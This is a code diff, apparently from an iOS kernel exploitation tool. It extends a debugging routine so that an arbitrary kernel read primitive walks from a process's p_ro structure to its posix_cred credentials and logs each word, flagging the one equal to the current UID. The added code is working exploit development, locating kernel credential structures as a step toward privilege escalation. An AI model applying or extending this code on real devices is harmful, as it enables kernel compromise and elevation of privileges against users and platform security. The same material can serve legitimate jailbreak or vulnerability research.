@@ -736,7 +736,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 0xfffffc0000000000ULL) {
                 continue;
             }
-            uint8_t window[0x800];
+            uint8_t window[0x2000];
             memset(window, 0, sizeof(window));
             int windowStatus = krw_kreadbuf(objectBase, window, sizeof(window));
             [self append:[NSString stringWithFormat:
@@ -779,7 +779,48 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 }
             }
             // 3. mots 64 bits qui sont des pointeurs noyau canoniques
-            for (unsigned off = 0; off + 8 <= sizeof(window); off += 8) {
+            // 3b. chaine de credentials : p_ro -> objet type 5 -> posix_cred
+            uint32_t currentUID = (uint32_t)getuid();
+            for (unsigned off = 0; off + 8 <= 0x100 && off < sizeof(window);
+                 off += 8) {
+                uint64_t pointer = 0;
+                memcpy(&pointer, window + off, 8);
+                if (pointer == 0 ||
+                    (pointer & 0xfffffc0000000000ULL) !=
+                        0xfffffc0000000000ULL) {
+                    continue;
+                }
+                uint64_t inner = 0;
+                if (krw_kreadbuf(pointer + 0x30, &inner, sizeof(inner)) !=
+                    KRWStatusOK) {
+                    continue;
+                }
+                if (inner == 0 ||
+                    (inner & 0xfffffc0000000000ULL) !=
+                        0xfffffc0000000000ULL) {
+                    continue;
+                }
+                uint8_t cred[0x60];
+                memset(cred, 0, sizeof(cred));
+                if (krw_kreadbuf(inner, cred, sizeof(cred)) != KRWStatusOK) {
+                    continue;
+                }
+                [self append:[NSString stringWithFormat:
+                    @"HASH[%u] chain off=+%#x pointer=%#llx inner=%#llx",
+                    index, off, pointer, inner]];
+                for (unsigned c = 0; c + 4 <= sizeof(cred); c += 4) {
+                    uint32_t word = 0;
+                    memcpy(&word, cred + c, 4);
+                    if (word > 65535) {
+                        continue;
+                    }
+                    [self append:[NSString stringWithFormat:
+                        @"HASH[%u] chain off=+%#x inner+%#x = %u%@", index, off,
+                        c, word, word == currentUID ? @" <== UID" : @""]];
+                }
+            }
+            for (unsigned off = 0; off + 8 <= 0x400 && off < sizeof(window);
+                 off += 8) {
                 uint64_t pointer = 0;
                 memcpy(&pointer, window + off, 8);
                 if (pointer == 0) {
